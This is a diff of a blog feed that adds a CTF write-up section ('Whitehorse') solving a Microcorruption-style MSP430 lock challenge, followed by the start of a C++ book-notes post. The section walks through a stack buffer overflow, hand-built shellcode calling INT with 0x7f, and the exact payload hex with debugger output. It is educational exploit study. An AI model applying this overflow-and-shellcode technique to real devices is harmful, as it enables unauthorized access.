@@ -6,6 +6,7 @@
 &lt;ul&gt;
 &lt;li&gt;&lt;a href="#johannesburg" id="id1"&gt;Johannesburg&lt;/a&gt;&lt;/li&gt;
 &lt;li&gt;&lt;a href="#reykjavik" id="id2"&gt;Reykjavik&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="#whitehorse" id="id3"&gt;Whitehorse&lt;/a&gt;&lt;/li&gt;
 &lt;/ul&gt;
 &lt;/aside&gt;
 &lt;p&gt;&lt;/p&gt;
@@ -175,6 +176,86 @@ Go back to the world map to see what new warehouses they find.
 The CPU completed in 22714 cycles.&lt;/pre&gt;
 &lt;p&gt;Again, it seems like not being bogged down in the details (e.g. the &lt;cite&gt;enc&lt;/cite&gt; function)
 pays off.&lt;/p&gt;
+&lt;/section&gt;
+&lt;section id="whitehorse"&gt;
+&lt;h2&gt;&lt;a href="#whitehorse"&gt;Whitehorse&lt;/a&gt;&lt;/h2&gt;
+&lt;p&gt;This level closely resembles Johannesburg, but with the notable difference of
+containing no &lt;cite&gt;unlock_door&lt;/cite&gt; function. Again, &lt;cite&gt;main&lt;/cite&gt; calls a single &lt;cite&gt;login&lt;/cite&gt; function
+where we see a new &lt;cite&gt;conditional_unlock_door&lt;/cite&gt; function&lt;/p&gt;
+&lt;pre class="m-code"&gt;44f4 &amp;lt;login&amp;gt;
+44f4:  3150 f0ff      add     #0xfff0, sp
+44f8:  3f40 7044      mov     #0x4470 &amp;quot;Enter the password to continue.&amp;quot;, r15
+44fc:  b012 9645      call    #0x4596 &amp;lt;puts&amp;gt;
+4500:  3f40 9044      mov     #0x4490 &amp;quot;Remember: passwords are between 8 and 16 characters.&amp;quot;, r15
+4504:  b012 9645      call    #0x4596 &amp;lt;puts&amp;gt;
+4508:  3e40 3000      mov     #0x30, r14
+450c:  0f41           mov     sp, r15
+450e:  b012 8645      call    #0x4586 &amp;lt;getsn&amp;gt;
+4512:  0f41           mov     sp, r15
+4514:  b012 4644      call    #0x4446 &amp;lt;conditional_unlock_door&amp;gt;
+4518:  0f93           tst     r15
+451a:  0324           jz      #0x4522 &amp;lt;login+0x2e&amp;gt;
+451c:  3f40 c544      mov     #0x44c5 &amp;quot;Access granted.&amp;quot;, r15
+4520:  023c           jmp     #0x4526 &amp;lt;login+0x32&amp;gt;
+4522:  3f40 d544      mov     #0x44d5 &amp;quot;That password is not correct.&amp;quot;, r15
+4526:  b012 9645      call    #0x4596 &amp;lt;puts&amp;gt;
+452a:  3150 1000      add     #0x10, sp
+452e:  3041           ret&lt;/pre&gt;
+&lt;p&gt;Right away we notice that we have a 30 bytes input buffer from &lt;cite&gt;0x4508&lt;/cite&gt; and that
+the same exploit from the jump in the stack pointer right before the end of
+&lt;cite&gt;login&lt;/cite&gt; might be usable. Sending a &lt;cite&gt;pattern&lt;/cite&gt; payload confirms it (from &lt;cite&gt;0x452a&lt;/cite&gt;):&lt;/p&gt;
+&lt;pre class="m-code"&gt;&amp;gt; r sp+10
+   40b2:   655a 5a5a 665a 5a5a  eZZZfZZZ
+   40ba:   675a 5a5a 685a 5a5a  gZZZhZZZ
+   40c2:   695a 5a5a 6a5a 5a5a  iZZZjZZZ
+   40ca:   6b5a 5a5a 6c5a 5a5a  kZZZlZZZ&lt;/pre&gt;
+&lt;p&gt;So it's clear we can manipulate the instruction pointer when &lt;cite&gt;login&lt;/cite&gt; returns,
+but now the question becomes to where? Previously we could jump to an existing
+memory location which would unlock the door, but now this is unavailable.&lt;/p&gt;
+&lt;p&gt;However, we still have access to the &lt;cite&gt;INT&lt;/cite&gt; function, which unlocks the door if
+provided the argument &lt;cite&gt;0x7f&lt;/cite&gt; as we could see in previous challenges.&lt;/p&gt;
+&lt;p&gt;It seems like we now have to make the instruction pointer point to some CPU
+instructions we crafted ourselves rather than a simple memory location!&lt;/p&gt;
+&lt;p&gt;Looking at instructions from &lt;cite&gt;conditional_unlock_door&lt;/cite&gt;, we can gather the pieces
+we need:&lt;/p&gt;
+&lt;pre class="m-code"&gt;445c:  3012 7e00      push    #0x7e
+4460:  b012 3245      call    #0x4532 &amp;lt;INT&amp;gt;&lt;/pre&gt;
+&lt;p&gt;we can see that the &lt;cite&gt;opcode&lt;/cite&gt; for &lt;cite&gt;call&lt;/cite&gt; is &lt;cite&gt;b012&lt;/cite&gt; and that the opcode for &lt;cite&gt;push&lt;/cite&gt;.
+is &lt;cite&gt;3012&lt;/cite&gt;.&lt;/p&gt;
+&lt;p&gt;To summarize, the plan is to&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;Store a memory location at index 16 of the input buffer (&lt;cite&gt;eZZZ&lt;/cite&gt;)&lt;/li&gt;
+&lt;li&gt;That memory location should point to somewhere in the input buffer itself where
+we stored CPU instructions to load &lt;cite&gt;0x7f&lt;/cite&gt; on the stack and then call &lt;cite&gt;INT&lt;/cite&gt;&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;So given the memory location must be at &lt;cite&gt;0x40b2&lt;/cite&gt;, we can point right after those
+2 bytes to &lt;cite&gt;0x40b4&lt;/cite&gt; (minding the endianness) and insert &lt;cite&gt;3012 7f00 b012 3245&lt;/cite&gt;,
+which would be &amp;quot;call &lt;cite&gt;INT&lt;/cite&gt; with &lt;cite&gt;0x7f&lt;/cite&gt;.&lt;/p&gt;
+&lt;pre class="m-code"&gt;&lt;span class="o"&gt;&amp;gt;&amp;gt;&amp;gt;&lt;/span&gt; &lt;span class="nb"&gt;print&lt;/span&gt;&lt;span class="p"&gt;((&lt;/span&gt;&lt;span class="sa"&gt;b&lt;/span&gt;&lt;span class="s2"&gt;&amp;quot;A&amp;quot;&lt;/span&gt;&lt;span class="o"&gt;*&lt;/span&gt;&lt;span class="mi"&gt;16&lt;/span&gt; &lt;span class="o"&gt;+&lt;/span&gt; &lt;span class="nb"&gt;bytearray&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;fromhex&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s2"&gt;&amp;quot;b440 3012 7f00 b012 3245&amp;quot;&lt;/span&gt;&lt;span class="p"&gt;))&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;hex&lt;/span&gt;&lt;span class="p"&gt;())&lt;/span&gt;
+&lt;span class="o"&gt;&amp;gt;&amp;gt;&amp;gt;&lt;/span&gt; &lt;span class="s1"&gt;&amp;#39;41414141414141414141414141414141b44030127f00b0123245&amp;#39;&lt;/span&gt;
+
+&lt;span class="n"&gt;Re&lt;/span&gt;&lt;span class="o"&gt;-&lt;/span&gt;&lt;span class="n"&gt;running&lt;/span&gt; &lt;span class="k"&gt;with&lt;/span&gt; &lt;span class="n"&gt;this&lt;/span&gt; &lt;span class="n"&gt;payload&lt;/span&gt; &lt;span class="ow"&gt;and&lt;/span&gt; &lt;span class="n"&gt;stepping&lt;/span&gt; &lt;span class="n"&gt;when&lt;/span&gt; &lt;span class="n"&gt;the&lt;/span&gt; &lt;span class="n"&gt;function&lt;/span&gt; &lt;span class="n"&gt;returns&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt; &lt;span class="n"&gt;we&lt;/span&gt; &lt;span class="n"&gt;can&lt;/span&gt;
+&lt;span class="n"&gt;see&lt;/span&gt; &lt;span class="n"&gt;that&lt;/span&gt; &lt;span class="n"&gt;it&lt;/span&gt; &lt;span class="n"&gt;seems&lt;/span&gt; &lt;span class="n"&gt;to&lt;/span&gt; &lt;span class="n"&gt;work&lt;/span&gt;&lt;span class="err"&gt;!&lt;/span&gt;&lt;/pre&gt;
+&lt;pre class="m-code"&gt;&amp;gt; r pc
+   40b4:   3012 7f00 b012 3245  0....2E
+   40bc:   0000 0000 0000 0000  ........
+   40c4:   0000 0000 0000 0000  ........
+   40cc:   0000 0000 0000 0000  ........&lt;/pre&gt;
+&lt;p&gt;and we can see the CPU processing the instruction we injected&lt;/p&gt;
+&lt;pre class="m-code"&gt;3012 7f00
+push #0x7f&lt;/pre&gt;
+&lt;p&gt;Stepping once more, we can see the instruction worked&lt;/p&gt;
+&lt;pre class="m-code"&gt;&amp;gt; r sp
+   40b2:   7f00 3012 7f00 b012  .0....
+   40ba:   3245 0000 0000 0000  2E......
+   40c2:   0000 0000 0000 0000  ........
+   40ca:   0000 0000 0000 0000  ........&lt;/pre&gt;
+&lt;p&gt;and we can see the stack grew over the &lt;cite&gt;0x40b4&lt;/cite&gt; location we injected in our buffer.&lt;/p&gt;
+&lt;p&gt;Now, moment of truth:&lt;/p&gt;
+&lt;pre&gt;Our operatives are entering the building.
+Go back to the world map to see what new warehouses they find.
+The CPU completed in 5178 cycles.&lt;/pre&gt;
+&lt;p&gt;Let's GO!&lt;/p&gt;
 &lt;/section&gt;
 </content><category term="blog"></category><category term="CTF"></category><category term="assembly"></category><category term="low level"></category></entry><entry><title>Lessons from Effective Modern C++ 14</title><link href="https://maxmcl.bitbucket.io/blog/emcpp/" rel="alternate"></link><published>2021-11-08T00:00:00-05:00</published><updated>2021-11-08T00:00:00-05:00</updated><author><name>maxmcl</name></author><id>tag:maxmcl.bitbucket.io,2021-11-08:/blog/emcpp/</id><summary type="html">&lt;p&gt;My personal notes from the book&lt;/p&gt;
 </summary><content type="html">&lt;p&gt;My personal notes from &lt;a href="https://www.oreilly.com/library/view/effective-modern-c/9781491908419/"&gt;Scott Meyer's awesome book&lt;/a&gt;.&lt;/p&gt;
